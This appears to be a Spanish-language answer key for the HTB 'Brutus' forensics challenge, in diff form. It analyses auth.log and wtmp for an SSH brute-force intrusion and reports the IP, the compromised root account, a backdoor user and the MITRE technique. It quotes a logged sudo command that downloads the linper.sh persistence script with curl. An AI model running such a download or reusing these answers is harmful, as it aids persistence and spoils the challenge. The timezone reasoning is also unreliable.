@@ -1,0 +1,53 @@
+PassWord > hacktheblue
+
+Descomprimir el ZIP 
+
+    unzip Brutus.zip 
+
+Leer el fichero auth.log para obtener la dirección IP desde donde se ha ahtacado con fuerza bruta
+
+    65.2.161.68
+
+
+Los intentos de fuerza bruta tuvieron éxito y el atacante obtuvo acceso a una cuenta en el servidor. ¿Cuál es el nombre de usuario de la cuenta?
+    
+    root
+
+Identifique la marca de tiempo UTC en la que el atacante inició sesión manualmente en el servidor y estableció una sesión de terminal para llevar a cabo sus objetivos. La hora de inicio de sesión será diferente a la hora de autenticación y se puede encontrar en el archivo wtmp.
+
+    Se usará el siguiente script que se encuentra en la carpeta: 
+
+        python utmp.py wtmp
+
+    Y la hora correspondiente es: 
+
+        "USER" "2549" "pts/1" "ts/1" "root" "65.2.161.68" ... "2024/03/06 07:32:45"
+
+    Al ser UTC (Una hora menos que MAdrid) sería: 
+
+        TIMESTAMP > 2024-03-06 06:32:45
+
+Las sesiones de inicio de sesión SSH se registran y se les asigna un número de sesión al iniciar sesión. ¿Cuál es el número de sesión asignado a la sesión del atacante para la cuenta de usuario de la pregunta 2?
+
+    systemd-logind[411]: New session 37 of user root.
+
+    El número de sesión es 37
+
+El atacante añadió un nuevo usuario como parte de su estrategia de persistencia en el servidor y le otorgó privilegios superiores. ¿Cuál es el nombre de esta cuenta?
+
+    cyberjunkie
+
+¿Cuál es el ID de la subtécnica MITRE ATT&CK que se utiliza para la persistencia mediante la creación de una nueva cuenta?
+
+    Persistence > Create Account > Local Account > T1136.001
+
+
+¿A qué hora finalizó la primera sesión SSH del atacante, según el archivo auth.log?
+
+    Mar  6 06:37:24 ip-172-31-35-28 sshd[2491]: Disconnected from user root 65.2.161.68 port 53184
+
+    2024-03-06 06:37:24
+
+El atacante inició sesión en su cuenta de acceso no autorizado y utilizó sus privilegios superiores para descargar un script. ¿Cuál es el comando completo ejecutado con sudo?
+
+    Mar  6 06:39:38 ip-172-31-35-28 sudo: cyberjunkie : TTY=pts/1 ; PWD=/home/cyberjunkie ; USER=root ; COMMAND=/usr/bin/curl https://raw.githubusercontent.com/montysecurity/linper/main/linper.sh
